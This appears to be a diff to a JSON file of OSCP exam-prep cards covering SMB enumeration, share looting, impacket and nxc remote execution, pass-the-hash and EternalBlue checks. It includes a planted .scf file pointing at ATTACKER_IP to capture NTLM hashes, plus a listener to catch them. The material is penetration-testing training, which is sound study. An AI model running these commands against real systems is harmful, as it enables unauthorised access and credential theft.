@@ -2723,8 +2723,8 @@
     "explanation": "Null-session share listing. The first thing to run against 445"
    },
    {
-    "cmd": "smbmap -H $IP -u '' -p ''",
-    "explanation": "The same listing with a permissions column, which tells you which shares are actually worth opening"
+    "cmd": "nxc smb $IP -u '' -p '' --shares",
+    "explanation": "The same null-session listing with a READ / WRITE column, which tells you which shares are actually worth opening"
    },
    {
     "cmd": "enum4linux-ng $IP -A",
@@ -2790,7 +2790,7 @@
     "need": "target"
    }
   ],
-  "expected": "A share table with Sharename, Type and Comment columns, or smbmap's version with a Permissions column reading NO ACCESS, READ ONLY or READ, WRITE. enum4linux-ng prints sectioned output for OS information, users, groups, shares and password policy. The vuln scripts print a block per script with a VULNERABLE or NOT VULNERABLE state, or nothing.",
+  "expected": "A share table with Sharename, Type and Comment columns, or nxc's version with a Permissions column reading READ, WRITE or READ,WRITE (blank means no access). enum4linux-ng prints sectioned output for OS information, users, groups, shares and password policy. The vuln scripts print a block per script with a VULNERABLE or NOT VULNERABLE state, or nothing.",
   "interpretation": "NT_STATUS_ACCESS_DENIED on the share listing is the ordinary modern answer and it does not mean there are no shares - it means anonymous listing is off. That is a complete result for the null session, and it is also your cue to retry the moment you have any credential, including guest. Ignore the default plumbing: IPC$, ADMIN$, C$ and print$ appear almost everywhere and are not findings; a share with a name someone chose is. Permissions matter more than existence, and READ, WRITE on anything is worth checking immediately for a path that something else executes or serves. Two specific traps. A share listed as readable can still deny you at the directory level, so always try to connect rather than trusting the table. And if the host only speaks the oldest SMB dialect, a current client may refuse the connection outright with a protocol negotiation error - that looks like a dead service but is a client-side setting, so lower the minimum protocol before writing the port off. On the vulnerability side, the SMB vuln scripts need enough anonymous access to fingerprint the stack, so they frequently report that they could not determine the state, which is not the same as not vulnerable; and on current exam machines a memory-corruption SMB exploit is rarely the intended route, so read the result, record it, and do not build your whole plan on it.\n\nsmb-os-discovery needs SMBv1, which modern Windows does not enable, so an empty result from that script is a statement about the protocol rather than about the host - use the other scripts or nxc instead.\n\nIf ms17-010 does report vulnerable, use a manual exploit rather than the Metasploit module: the module locks your one allowed machine, and AutoBlue or send_and_execute does the same job without spending it.\n\nRecord the product and version exactly as the scan printed them, then search that string. A version number is the one finding that works on every service, and it is the cheapest check you have - one search decides whether the rest of this card is the fast path or the slow one. Read any exploit with searchsploit -x before running it: confirm the version and platform match, and never run an unreviewed PoC against a scored machine.",
   "decision": [
    {
@@ -2830,10 +2830,6 @@
     "note": "ShareName is a placeholder - substitute a share from your listing."
    },
    {
-    "cmd": "smbmap -H $IP -u '' -p '' -r",
-    "explanation": "Recursive file listing across everything readable, so you see filenames without downloading"
-   },
-   {
     "cmd": "smbclient //$IP/ShareName -N -c 'recurse;prompt;mget *'",
     "explanation": "Download a whole share recursively in one command",
     "note": "ShareName is a placeholder. Download into an empty directory and treat the files as untrusted."
@@ -2855,6 +2851,14 @@
     "cmd": "nxc_plus -t $IP -u user -p 'password'",
     "explanation": "nxc_plus with a credential - shares, users, password policy and secrets dumping where permitted",
     "note": "Needs nxc_plus installed; see its own card."
+   },
+   {
+    "cmd": "smbmap -H $IP -u '' -p ''",
+    "explanation": "The same listing with a permissions column, which tells you which shares are actually worth opening. smbmap often fails on SMB-signed targets with ECONNRESET (error 104). Prefer nxc smb --shares or smbclient -L which handle signing correctly."
+   },
+   {
+    "cmd": "smbmap -H $IP -u '' -p '' -r",
+    "explanation": "Recursive file listing across everything readable, so you see filenames without downloading. smbmap often fails on SMB-signed targets with ECONNRESET (error 104). Prefer nxc smb --shares or smbclient -L which handle signing correctly."
    }
   ],
   "ports": [
@@ -5099,7 +5103,7 @@
   "env": "kali",
   "title": "SMB exploitation - shares, exec and EternalBlue (139, 445)",
   "objective": "Turn SMB access into files you can read, files you can plant, or a shell - in that order of likelihood.",
-  "description": "SMB is the single most productive non-web service on OSCP. Three separate routes live here: reading what anonymous access already gives you, writing somewhere that something else executes, and running code directly with a credential.",
+  "description": "SMB is the single most productive non-web service on OSCP. The routes, cheapest first: anonymous read, then browsing with any valid user credential, then running commands - which needs local admin (Pwn3d!) - and EternalBlue or a planted .scf as the exceptions.",
   "ports": [
    "139",
    "445"
@@ -5107,22 +5111,31 @@
   "commands": [
    {
     "cmd": "smbclient -N //$IP/'<SHARE>' -c 'recurse ON; prompt OFF; mget *'",
-    "explanation": "Pull an anonymous share down whole. Scripts, backups and config files on a share are where credentials come from"
+    "explanation": "Pull an anonymous share down whole. Scripts, backups and config files on a share are where credentials come from",
+    "section": "No credential - anonymous",
+    "callout": "The anonymous smbclient -N works only if the server allows null sessions (rare on Server 2016+). For any actual engagement the authenticated commands below are what you'll use most. They work with any valid user cred, not just admin."
    },
    {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -x whoami",
-    "explanation": "Command execution with a credential. Drop -x and add --shares or --sam to see what the account reaches first"
+    "cmd": "smbclient -N //$IP/'<SHARE>'",
+    "explanation": "Interactive. Then: mask \"\" then recurse ON then prompt OFF then mget * - mget silently pulls nothing if the mask is left at its default",
+    "section": "No credential - anonymous",
+    "fallback": true,
+    "useWhen": "the one-shot pull comes back empty, or you want to look before you pull"
    },
    {
-    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "explanation": "A SYSTEM shell when the account is a local admin. Try impacket-wmiexec instead if psexec is caught or the share write fails"
+    "cmd": "smbclient -L //$IP -U '<DOMAIN>\\<USER>%<PASS>'",
+    "explanation": "List every share this credential can see. Any valid user is enough. <DOMAIN> is the AD domain - for a local account put the box's hostname there",
+    "section": "Any valid credential - list, browse, pull"
    },
    {
-    "cmd": "nmap -Pn --script smb-vuln-ms17-010 -p 445 $IP",
-    "explanation": "Confirm EternalBlue before spending time on it. Only worth running against unpatched Windows 7 and 2008 era hosts"
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --shares",
+    "explanation": "Enumeration, any valid cred: the same share list with a READ / WRITE column, so you know which share to open and which one you can plant in",
+    "section": "Any valid credential - list, browse, pull",
+    "fallback": true,
+    "useWhen": "you want the READ / WRITE column, or smbclient -L errors"
    }
   ],
-  "expected": "The smbclient pull prints getting file lines, or NT_STATUS_ACCESS_DENIED. nxc prints Pwn3d! next to the host when the account can execute, and otherwise just [+] for a valid login. psexec prints a service upload then a shell as nt authority\\system. The nmap script prints State: VULNERABLE or nothing at all.",
+  "expected": "The smbclient pull prints getting file lines, or NT_STATUS_ACCESS_DENIED. smbclient -L with a credential prints the share table the account can see. nxc --shares adds READ / WRITE per share. nxc -x prints Pwn3d! next to the host when the account can execute, and otherwise just [+] for a valid login. psexec prints a service upload then a shell as nt authority\\system. The nmap script prints State: VULNERABLE or nothing at all.",
   "interpretation": "Work the three routes in order of cost. Anonymous read is free: pull every readable share down in full and grep it offline, because the win is almost always a credential in a script or an unattend file rather than a flag sitting in the open. Write access is next: a writable share is only a foothold if something reads from it, so look for a webroot, a scripts directory or a share something scheduled picks up - and remember a writable share is also where you plant an SCF or URL file to capture a hash from anyone browsing it. Execution is last because it needs a credential, and when you have one nxc tells you in a single line whether it is worth more than a login: Pwn3d! means local admin, a bare [+] means a valid password with no admin rights, which is still a finding and still feeds the rest of the set. EternalBlue is the exception to all of this - it needs nothing - but it is rare on current OSCP machines and the exploit is unstable enough that it is worth running only once the scan actually supports it. Do not burn a Metasploit use on it without checking you still have the allowance. Two mechanical traps waste more time here than any technique. smbclient mget pulls nothing unless you set mask \"\" first, so an empty download is usually your command and not an empty share. And every impacket tool wants -hashes LM:NT, so an NT hash on its own still needs the leading colon. If nxc gives a valid login but no Pwn3d! on a non-domain-joined Windows host, that can be UAC remote restrictions rather than missing rights - LocalAccountTokenFilterPolicy set to 1 is what removes it, and that is worth knowing exists rather than assuming the account is not admin.",
   "decision": [
    {
@@ -5163,28 +5176,76 @@
   ],
   "alternatives": [
    {
-    "cmd": "echo -e '[Shell]\\nCommand=2\\nIconFile=\\\\\\\\ATTACKER_IP\\\\share\\\\x.ico' > @x.scf && smbclient //$IP/'<SHARE>' -U '<USER>' -c 'put @x.scf'",
-    "explanation": "Writable share: drop a .scf whose icon is a UNC path to you. Anyone who browses the share authenticates to your listener - forced auth, not poisoning, so it is exam-legal"
+    "cmd": "smbclient //$IP/'<SHARE>' -U '<DOMAIN>\\<USER>%<PASS>'",
+    "explanation": "Interactive browse of one share - works with ANY valid cred. Once inside: ls, cd <dir>, get <file>, then recurse ON and mget * for a whole folder",
+    "section": "Any valid credential - list, browse, pull"
    },
    {
-    "cmd": "sudo impacket-smbserver share . -smb2support",
-    "explanation": "The listener that catches the Net-NTLMv2 from the .scf (or from xp_dirtree, or a UNC in an LFI). Then hashcat -m 5600. Responder only in -A analyse mode - poisoning is prohibited"
+    "cmd": "impacket-smbclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "The impacket client, same prompt idea (shares, use <SHARE>, ls, cd, get, mget *). One syntax for a password, a hash or a ticket, like psexec and secretsdump",
+    "section": "Any valid credential - list, browse, pull",
+    "fallback": true,
+    "useWhen": "you hold only an NT hash, or Linux smbclient fails (signing, dialect, NT_STATUS errors)"
    },
    {
-    "cmd": "smbclient -N //$IP/'<SHARE>'",
-    "explanation": "Interactive. Then: mask \"\" then recurse ON then prompt OFF then mget * - mget silently pulls nothing if the mask is left at its default"
+    "cmd": "impacket-smbclient '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
+    "explanation": "Pass the hash into the same prompt. The leading colon is the empty LM half",
+    "section": "Any valid credential - list, browse, pull",
+    "fallback": true
    },
    {
-    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
-    "explanation": "Pass the hash. The leading colon is the empty LM half - omit it and it fails without saying why"
-   },
-   {
-    "cmd": "impacket-smbexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "explanation": "When psexec is caught or the ADMIN$ write fails. Noisier output, no file written to disk"
+    "cmd": "smbclient //$IP/'<SHARE>' -U '<DOMAIN>\\<USER>%<PASS>' -c 'recurse ON; prompt OFF; mget *'",
+    "explanation": "Pull a whole share with the credential (authenticated mget). Then grep the download offline for passwords",
+    "section": "Any valid credential - list, browse, pull"
    },
    {
     "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -M spider_plus",
-    "explanation": "Walk every readable share and index it, instead of guessing which one holds the credential"
+    "explanation": "Walk every readable share and index it, instead of guessing which one holds the credential",
+    "section": "Any valid credential - list, browse, pull",
+    "fallback": true,
+    "useWhen": "there are too many shares to pull by hand"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -x whoami",
+    "explanation": "Execution, admin only: runs whoami through SMB. Works only where nxc printed (Pwn3d!) for this cred - a plain [+] login gets access denied",
+    "section": "Local admin only - run commands (Pwn3d! on SMB)",
+    "needs": "admin"
+   },
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "A SYSTEM shell when the account is a local admin. Try impacket-wmiexec instead if psexec is caught or the share write fails",
+    "section": "Local admin only - run commands (Pwn3d! on SMB)",
+    "needs": "admin"
+   },
+   {
+    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
+    "explanation": "Pass the hash. The leading colon is the empty LM half - omit it and it fails without saying why",
+    "section": "Local admin only - run commands (Pwn3d! on SMB)",
+    "needs": "admin",
+    "fallback": true,
+    "useWhen": "you hold an NT hash, or psexec is caught"
+   },
+   {
+    "cmd": "impacket-smbexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "When psexec is caught or the ADMIN$ write fails. Noisier output, no file written to disk",
+    "section": "Local admin only - run commands (Pwn3d! on SMB)",
+    "needs": "admin",
+    "fallback": true
+   },
+   {
+    "cmd": "nmap -Pn --script smb-vuln-ms17-010 -p 445 $IP",
+    "explanation": "Confirm EternalBlue before spending time on it. Only worth running against unpatched Windows 7 and 2008 era hosts",
+    "section": "No credential - EternalBlue"
+   },
+   {
+    "cmd": "echo -e '[Shell]\\nCommand=2\\nIconFile=\\\\\\\\ATTACKER_IP\\\\share\\\\x.ico' > @x.scf && smbclient //$IP/'<SHARE>' -U '<USER>' -c 'put @x.scf'",
+    "explanation": "Writable share: drop a .scf whose icon is a UNC path to you. Anyone who browses the share authenticates to your listener - forced auth, not poisoning, so it is exam-legal",
+    "section": "Writable share - capture a hash"
+   },
+   {
+    "cmd": "sudo impacket-smbserver share . -smb2support",
+    "explanation": "The listener that catches the Net-NTLMv2 from the .scf (or from xp_dirtree, or a UNC in an LFI). Then hashcat -m 5600. Responder only in -A analyse mode - poisoning is prohibited",
+    "section": "Writable share - capture a hash"
    }
   ],
   "links": [
@@ -5203,7 +5264,8 @@
     "url": "https://github.com/Pennyw0rth/NetExec"
    }
   ],
-  "priority": 7
+  "priority": 7,
+  "workflow": true
  },
  {
   "id": "v6-exp-snmp",
@@ -21528,9 +21590,13 @@
     "explanation": "Lists shares on this host with your READ/WRITE permission against each"
    },
    {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus",
-    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful",
-    "note": "Walking every readable share takes minutes on a host with real content — measured over 150s. Let it finish; the JSON index is written at the end."
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True",
+    "explanation": "Small-file spider (default, fast - configs, scripts, small binaries): walks every readable share, indexes it and downloads each file under 50 KB to ~/.nxc/modules/nxc_spider_plus/$IP/ - grep that folder, then read the JSON index for what was left behind",
+    "callout": "The default 50KB cap skips installers and large binaries. Look at the output 'Files filtered' count - if non-zero, consider re-running with a higher cap or grab specific files with smbclient."
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True MAX_FILE_SIZE=10485760",
+    "explanation": "Medium-file spider (10 MB cap, catches installers/tools): the re-run when the small pass printed a non-zero Files filtered count"
    }
   ],
   "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
@@ -21560,12 +21626,16 @@
    },
    {
     "cmd": "smbmap -H $IP -u user -p 'password' -d domain.local -r --depth 3",
-    "explanation": "Alternative share browser with a readable recursive tree"
+    "explanation": "Alternative share browser with a readable recursive tree. smbmap often fails on SMB-signed targets with ECONNRESET (error 104). Prefer nxc smb --shares or smbclient -L which handle signing correctly."
    },
    {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider 'ShareName' --content",
     "explanation": "Indexes one named share rather than all of them",
     "note": "--spider_plus is not an nxc flag - it is a module, invoked as -M spider_plus. The built-in spider names its share with --spider, so this is the flag-based equivalent of indexing one named share."
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus -o DOWNLOAD_FLAG=True MAX_FILE_SIZE=1073741824",
+    "explanation": "No cap (1 GB, slow, mostly pointless unless hunting large data file leaks). Files filtered also counts the .ico and .lnk files it always skips, so a small count after this run is not a missed file"
    }
   ],
   "links": [
@@ -30295,7 +30365,7 @@
    },
    {
     "cmd": "smbmap -H $IP -u '<USER>' -p '<PASS>' -R",
-    "explanation": "Recursive listing with permissions"
+    "explanation": "Recursive listing with permissions. smbmap often fails on SMB-signed targets with ECONNRESET (error 104). Prefer nxc smb --shares or smbclient -L which handle signing correctly."
    },
    {
     "cmd": "rpcclient -U '<USER>%<PASS>' $IP -c 'queryuser 0x1f4'",
@@ -30327,6 +30397,77 @@
   "seeAlso": [],
   "links": [],
   "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-impacket-smbclient",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "impacket-smbclient - SMB with a password, a hash or a ticket",
+  "description": "impacket's SMB client: the smbclient prompt, with the impacket target syntax. Supports pass-the-hash and Kerberos the same way psexec and secretsdump do, and is the one to reach for when Linux smbclient fails on a target.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "usage: smbclient.py [-h] [-inputfile INPUTFILE] [-outputfile OUTPUTFILE]\n                    [-debug] [-ts] [-hashes LMHASH:NTHASH] [-no-pass] [-k]\n                    [-aesKey hex key] [-dc-ip ip address]\n                    [-target-ip ip address] [-port [destination port]]\n                    target\n\nSMB client implementation.\n\npositional arguments:\n  target                [[domain/]username[:password]@]<targetName or address>\n\noptions:\n  -h, --help            show this help message and exit\n  -inputfile INPUTFILE  input file with commands to execute in the mini shell\n  -outputfile OUTPUTFILE\n                        Output file to log smbclient actions in\n  -debug                Turn DEBUG output ON\n  -ts                   Adds timestamp to every logging output\n\nauthentication:\n  -hashes LMHASH:NTHASH\n                        NTLM hashes, format is LMHASH:NTHASH\n  -no-pass              don't ask for password (useful for -k)\n  -k                    Use Kerberos authentication. Grabs credentials from\n                        ccache file (KRB5CCNAME) based on target parameters.\n                        If valid credentials cannot be found, it will use the\n                        ones specified in the command line\n  -aesKey hex key       AES key to use for Kerberos Authentication (128 or 256\n                        bits)\n\nconnection:\n  -dc-ip ip address     IP Address of the domain controller. If omitted it\n                        will use the domain part (FQDN) specified in the\n                        target parameter\n  -target-ip ip address\n                        IP Address of the target machine. If omitted it will\n                        use whatever was specified as target. This is useful\n                        when target is the NetBIOS name and you cannot resolve\n                        it\n  -port [destination port]\n                        Destination port to connect to SMB Server",
+  "commands": [
+   {
+    "cmd": "impacket-smbclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "Password auth. With an NT hash as the Active cred this line becomes -hashes :NT by itself"
+   },
+   {
+    "cmd": "impacket-smbclient '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
+    "explanation": "Pass the hash. The leading colon is the empty LM half"
+   },
+   {
+    "cmd": "KRB5CCNAME='<USER>.ccache' impacket-smbclient -k -no-pass '<DOMAIN>'/'<USER>'@'<HOSTNAME>.<DOMAIN>' -dc-ip $DC_IP -target-ip $IP",
+    "explanation": "Kerberos with a ticket from impacket-getTGT. Name the box by its FQDN - Kerberos fails against a bare IP - and -target-ip connects without an /etc/hosts entry"
+   },
+   {
+    "cmd": "impacket-smbclient '<USER>':'<PASS>'@$IP",
+    "explanation": "A local account: no domain part"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "shares",
+    "explanation": "Inside the prompt: list the shares"
+   },
+   {
+    "cmd": "use '<SHARE>'",
+    "explanation": "Inside the prompt: open one, then ls, cd <dir>, get <file>"
+   },
+   {
+    "cmd": "mget *",
+    "explanation": "Inside the prompt: every file in the current directory. tree shows the whole share first"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use smbclient --pw-nt-hash from the SMB card instead."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-exp-smb",
+    "title": "SMB exploitation - shares, exec and EternalBlue (139, 445)",
+    "why": "where these lines sit in the SMB method"
+   }
+  ],
+  "links": [],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
   "mine": false
  },
  {
